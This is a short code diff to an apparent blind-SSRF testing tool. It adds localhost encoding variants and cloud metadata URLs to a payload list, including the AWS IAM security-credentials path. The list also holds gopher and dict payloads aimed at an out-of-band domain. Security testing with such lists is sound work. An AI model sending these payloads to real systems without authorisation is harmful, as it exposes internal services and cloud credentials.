@@ -308,6 +308,17 @@ def generate_oob_payloads(oob_domain: str) -> List[str]:
         f"http://[::ffff:127.0.0.1]@{oob_domain}/",
         f"gopher://{oob_domain}/_",
         f"dict://{oob_domain}:11211/",
+        # IP/parser variants for localhost and metadata services.
+        "http://127.0.0.1:80/",
+        "http://127.1/",
+        "http://2130706433/",
+        "http://0x7f000001/",
+        "http://[::1]/",
+        "http://169.254.169.254/latest/meta-data/",
+        "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        "http://metadata.google.internal/computeMetadata/v1/",
+        "http://100.100.100.200/latest/meta-data/",
+        "http://192.0.0.192/latest/meta-data/",
     ]
 
 def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str,
